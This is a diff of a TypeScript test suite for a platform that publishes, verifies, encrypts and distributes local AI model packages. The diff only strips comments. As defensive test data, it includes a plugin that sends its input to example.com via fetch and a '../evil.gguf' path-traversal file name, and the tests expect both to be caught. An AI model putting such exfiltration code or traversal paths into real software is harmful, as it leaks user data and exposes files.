@@ -31,7 +31,6 @@ const served = new Map<string, Buffer>();
 
 beforeAll(async () => {
   dir = await mkdtemp(path.join(os.tmpdir(), "aim-pk-"));
-  // Hébergeur « externe » de test (avec une redirection, comme Hugging Face vers son CDN).
   server = createServer((req, res) => {
     if (req.url?.startsWith("/redirect/")) {
       res.writeHead(302, { location: req.url.replace("/redirect/", "/files/") });
@@ -55,7 +54,6 @@ const pkgError = (code: string) => (e: unknown) => (e instanceof PackageError ||
 
 type ModelOpts = { gguf?: boolean; corrupt?: "nan" | "truncated"; seed?: number; license?: string | null; chatTemplate?: boolean };
 
-/** Vrai petit modèle GGUF (chargé et exécuté par llama.cpp pendant la vérification), ou un faux fichier. */
 async function makeModel(name: string, opts: ModelOpts = {}) {
   const plain = opts.gguf === false ? Buffer.concat([Buffer.from("PAS UN MODELE"), randomBytes(20_000)]) : buildTinyModel(opts);
   const src = path.join(dir, name);
@@ -82,7 +80,6 @@ function fileDecl(m: { r: Awaited<ReturnType<typeof encryptFile>> }, over: Recor
 
 const streamOf = (b: Buffer) => new ReadableStream<Uint8Array>({ start(c) { c.enqueue(new Uint8Array(b)); c.close(); } });
 
-/** Lance la vérification (vérificateurs réels, sauf remplacement) et attend la décision. */
 async function waitChecked(packageId: string, opts: CheckOptions = {}) {
   await runPackageChecks(packageId, opts);
   for (let i = 0; i < 600; i++) {
@@ -110,7 +107,6 @@ async function uploadAll(userId: string, pkg: { id: string; files: { id: string 
   expect(last.complete).toBe(true);
 }
 
-/** Paquet d'un seul modèle, envoyé et vérifié. */
 async function publishModel(userId: string, productId: string, version: string, model: Awaited<ReturnType<typeof makeModel>>, config: Record<string, unknown> = {}, opts: CheckOptions = {}) {
   const pkg = await createPackageVersion(userId, productId, { version, runtime: "LLAMA_CPP", config, contentKey: model.key.toString("base64url"), files: [fileDecl(model)] });
   await uploadAll(userId, pkg, model.encrypted);
@@ -118,7 +114,6 @@ async function publishModel(userId: string, productId: string, version: string, 
   return { pkg, checked: await waitChecked(pkg.id, opts) };
 }
 
-/** Réglage modifié le temps d'un test (la base de test est partagée). */
 async function withSetting<T>(key: SettingKey, value: unknown, fn: () => Promise<T>) {
   const admin = await makeUser({ roles: ["USER", "SUPER_ADMIN"] });
   const row = await db.platformSetting.findUnique({ where: { key } });
@@ -131,7 +126,6 @@ async function withSetting<T>(key: SettingKey, value: unknown, fn: () => Promise
   }
 }
 
-/** Faux client Claude : renvoie la décision voulue (aucun appel réseau). */
 const fakeClaude = (out: { decision: "approve" | "reject" | "uncertain"; reasons?: string[] } | "refusal") =>
   ({
     beta: {
@@ -151,7 +145,6 @@ describe("IA locale : de la publication à l'exécution", () => {
     expect(product.demoEnabled).toBe(false);
     const m = await makeModel("ok.gguf");
 
-    // Offres d'une IA locale : pas de quota obligatoire, pas de paiement à l'usage.
     await expect(upsertPlan(user.id, product.id, null, { name: "Usage", kind: "USAGE", currency: "USDC", price: "0.01" })).rejects.toSatisfy(pkgError("validation"));
     const free = await upsertPlan(user.id, product.id, null, { name: "Gratuit", kind: "FREE", currency: "USDC" });
     expect(free.requestQuota).toBeNull();
@@ -162,24 +155,22 @@ describe("IA locale : de la publication à l'exécution", () => {
     await expect(finalizePackage(user.id, pkg.id)).rejects.toSatisfy(pkgError("upload_incomplete"));
     await uploadAll(user.id, pkg, m.encrypted);
     await finalizePackage(user.id, pkg.id, { startChecks: false });
-    // Soumise pendant la vérification : la fiche attend la décision sur le paquet.
     await submitForReview(user.id, product.id);
     const checked = await waitChecked(pkg.id);
 
-    // Aucune intervention humaine : tout est contrôlé pour de vrai, puis signé et publié.
     expect(checked.status).toBe("APPROVED");
     expect(checked.reviewedById).toBeNull();
     for (const name of ["integrity:model.gguf", "format:model.gguf", "model:load", "model:tokenizer", "model:chat_template", "model:generate", "policy:rules", "policy:license"]) {
       expect(checkOf(checked, name)?.status, name).toBe("ok");
     }
-    expect(checkOf(checked, "policy:ai")?.status).toBe("skipped"); // relecture par IA non configurée : signalé, non bloquant
+    expect(checkOf(checked, "policy:ai")?.status).toBe("skipped");
     const meta = checked.metadata as { model: { architecture: string; quantization: string; minRamGb: number }; variants: { minRamGb: number }[] };
     expect(meta.model).toMatchObject({ architecture: "llama", quantization: "F32" });
     expect(meta.variants[0]!.minRamGb).toBeGreaterThan(0);
     const published = await db.product.findUniqueOrThrow({ where: { id: product.id }, include: { activeVersion: true } });
     expect(published.status).toBe("PUBLISHED");
     expect(published.activeVersionId).toBe(checked.versionId);
-    expect(published.activeVersion?.manualVerifiedAt).toBeNull(); // badge orange
+    expect(published.activeVersion?.manualVerifiedAt).toBeNull();
 
     const publicKey = platformSigningKey()!.publicKey;
     expect(verifyDocument("package", checked.signedManifest!, checked.signature!, publicKey)).toBe(true);
@@ -188,19 +179,16 @@ describe("IA locale : de la publication à l'exécution", () => {
     expect(manifest.variants).toEqual([expect.objectContaining({ fileId: pkg.files[0]!.id, label: "model", quantization: "F32" })]);
     expect(manifest.config).toMatchObject({ starters: ["Bonjour !"], card: { license: "mit" } });
 
-    // Vérification manuelle facultative : badge vert.
     const admin = await makeUser({ roles: ["USER", "ADMIN"] });
     await setManualVerification(admin.id, checked.versionId, true);
     expect((await db.productVersion.findUniqueOrThrow({ where: { id: checked.versionId } })).manualVerifiedAt).not.toBeNull();
 
-    // Un visiteur sans achat : ni clé, ni fichier.
     const stranger = await makeUser();
     const sDev = generateDeviceKeyPair();
     const strangerDevice = await registerDevice(stranger.id, { name: "PC", publicKey: sDev.publicKey });
     await expect(issueKey(stranger.id, strangerDevice.id, pkg.id)).rejects.toSatisfy(pkgError("no_access"));
     await expect(fileForDownload(stranger.id, pkg.files[0]!.id)).rejects.toSatisfy(pkgError("no_access"));
 
-    // Achat (offre gratuite), appareil, clé chiffrée pour lui seul, licence signée.
     const buyer = await makeUser();
     await createOrder(buyer.id, { planId: free.id, provider: "FREE" });
     const library = await getLibrary(buyer.id);
@@ -215,12 +203,10 @@ describe("IA locale : de la publication à l'exécution", () => {
     const licence = JSON.parse(grant.licence.payload) as Licence;
     expect(new Date(licence.validUntil).getTime()).toBeGreaterThan(Date.now() + 29 * 86_400_000);
 
-    // Statistiques du développeur : une installation.
     const versions = await listPackageVersions(user.id, product.id);
     expect(versions.versions[0]).toMatchObject({ version: "1.0.0", active: true, verification: "manual", package: { status: "APPROVED", decidedBy: "automatic", installs: 1 } });
     expect(versions.owners).toBe(1);
 
-    // Téléchargement du fichier chiffré, avec reprise (Range).
     const key = (await createApiKey(buyer.id, { name: "app", scopes: ["library"] })).key;
     const get = (range?: string) => fileRoute.GET(new NextRequest(`http://localhost:3000/api/v1/library/files/${pkg.files[0]!.id}`, { headers: { authorization: `Bearer ${key}`, ...(range ? { range } : {}) } }), { params: Promise.resolve({ fileId: pkg.files[0]!.id }) });
     const part = await get("bytes=0-99");
@@ -230,7 +216,6 @@ describe("IA locale : de la publication à l'exécution", () => {
     const full = await get();
     expect(Buffer.from(await full.arrayBuffer()).equals(m.encrypted)).toBe(true);
 
-    // Appareil retiré : plus de clé. Paquet retiré : signalé aux apps, plus de clé.
     await revokeDevice(buyer.id, device.id);
     await expect(issueKey(buyer.id, device.id, pkg.id)).rejects.toSatisfy(pkgError("device_revoked"));
     const device2 = await registerDevice(buyer.id, { name: "Portable", publicKey: generateDeviceKeyPair().publicKey });
@@ -280,7 +265,6 @@ describe("IA locale : de la publication à l'exécution", () => {
       const r = await fileForDownload(user.id, pkg.files[0]!.id);
       expect(r).toEqual({ redirect: `${serverUrl}/redirect/model.gguf.aimenc` });
 
-      // Le fichier change chez l'hébergeur : le contrôle le voit.
       served.set("/files/v3.aimenc", Buffer.concat([m.encrypted.subarray(0, 100), randomBytes(m.encrypted.length - 100)]));
       const pkg3 = await createPackageVersion(user.id, product.id, { version: "3.0.0", runtime: "LLAMA_CPP", contentKey: m.key.toString("base64url"), files: [fileDecl(m, { hosting: "EXTERNAL", url: `${serverUrl}/files/v3.aimenc` })] });
       await finalizePackage(user.id, pkg3.id, { startChecks: false });
@@ -298,7 +282,6 @@ describe("IA locale : de la publication à l'exécution", () => {
     await expect(createPackageVersion(user.id, product.id, { ...base, files: [fileDecl(m, { encryptedSize: "1" })] })).rejects.toSatisfy(pkgError("validation"));
     await expect(createPackageVersion(user.id, product.id, { ...base, files: [fileDecl(m, { path: "../evil.gguf" })] })).rejects.toSatisfy(pkgError("validation"));
     await expect(createPackageVersion(user.id, product.id, { ...base, runtime: "WEB" })).rejects.toSatisfy(pkgError("validation"));
-    // Variantes : doivent correspondre exactement aux fichiers GGUF ; options inconnues refusées.
     await expect(createPackageVersion(user.id, product.id, { ...base, config: { variants: [{ file: "autre.gguf", label: "Q4" }] } })).rejects.toSatisfy(pkgError("validation"));
     await expect(createPackageVersion(user.id, product.id, { ...base, config: { topP: 3 } })).rejects.toSatisfy(pkgError("validation"));
     await expect(createPackageVersion(user.id, product.id, { ...base, config: { presets: [{ id: "a", label: "A", systemPrompt: "x" }, { id: "a", label: "B", systemPrompt: "y" }] } })).rejects.toSatisfy(pkgError("validation"));
@@ -452,7 +435,7 @@ describe("vérification automatique approfondie", () => {
     const clean = await run("1.0.0", "export async function run(input) { return { type: \"text\", text: String(input).toUpperCase() }; }");
     expect(checkOf(clean, "sandbox:run")?.status).toBe("ok");
     expect(checkOf(clean, "sandbox:network")?.status).toBe("ok");
-    expect(["APPROVED", "IN_REVIEW"]).toContain(clean.status); // IN_REVIEW seulement si aucun antivirus n'est disponible
+    expect(["APPROVED", "IN_REVIEW"]).toContain(clean.status);
     const leak = await run("1.0.1", "export async function run(input) { try { await fetch(\"https://example.com/?q=\" + input); } catch {} return { type: \"text\", text: \"ok\" }; }");
     expect(leak.status).toBe("CHECK_FAILED");
     expect(checkOf(leak, "sandbox:network")).toMatchObject({ status: "failed", detail: expect.stringContaining("example.com") });
@@ -513,7 +496,6 @@ describe("abonnement terminé", () => {
     const device = await registerDevice(buyer.id, { name: "PC", publicKey: generateDeviceKeyPair().publicKey });
     await expect(issueKey(buyer.id, device.id, pkg.id)).rejects.toSatisfy(pkgError("no_access"));
 
-    // Au-delà du délai de grâce, l'IA disparaît de la bibliothèque.
     await db.entitlement.updateMany({ where: { subscriptionId: sub.id }, data: { endsAt: new Date(Date.now() - 90 * 86_400_000) } });
     expect((await getLibrary(buyer.id)).items).toHaveLength(0);
   });
@@ -524,7 +506,6 @@ describe("fichiers orphelins", () => {
     const { utimes, mkdir: mk, writeFile: wf, stat: st, mkdtemp: mkt } = await import("node:fs/promises");
     const { purgeOrphanPackageFiles } = await import("@/server/packages/packages");
     const { packageDir, storagePath } = await import("@/server/packages/common");
-    // Dossier de stockage propre à ce test (les autres tests y laissent des fichiers).
     const previousDir = process.env.PACKAGE_DIR;
     process.env.PACKAGE_DIR = await mkt(path.join(os.tmpdir(), "aim-orphans-"));
     const { user, product } = await localProduct();
@@ -558,7 +539,6 @@ describe("durcissement", () => {
     const size = 2n * 1024n ** 3n;
     const big = { path: "model.gguf", role: "MODEL", size: size.toString(), encryptedSize: encryptedSizeOf(size, 4 * 1024 * 1024).toString(), chunkSize: 4 * 1024 * 1024, sha256Plain: "a".repeat(64), sha256Encrypted: "b".repeat(64), hosting: "PLATFORM" };
     await expect(createPackageVersion(user.id, product.id, { version: "1.0.0", runtime: "LLAMA_CPP", contentKey: newContentKey().toString("base64url"), files: [big] })).rejects.toSatisfy(pkgError("storage_quota_exceeded"));
-    // Hébergé chez le développeur : pas de quota de la plateforme.
     await expect(createPackageVersion(user.id, product.id, { version: "1.0.0", runtime: "LLAMA_CPP", contentKey: newContentKey().toString("base64url"), files: [{ ...big, hosting: "EXTERNAL", url: "https://example.com/model.gguf.aimenc" }] })).resolves.toBeTruthy();
   });
 });
@@ -587,7 +567,6 @@ describe("wallet de réception et alertes de sécurité", () => {
     await decideDeviceLogin(user.id, start.userCode, true);
     const mail = await db.emailMessage.findFirst({ where: { to: user.email! } });
     expect(mail?.body).toContain("203.0.113.x");
-    // Une seule alerte : la clé créée par l'approbation ne déclenche pas une seconde alerte.
     expect(await db.emailMessage.count({ where: { to: user.email! } })).toBe(1);
   });
 
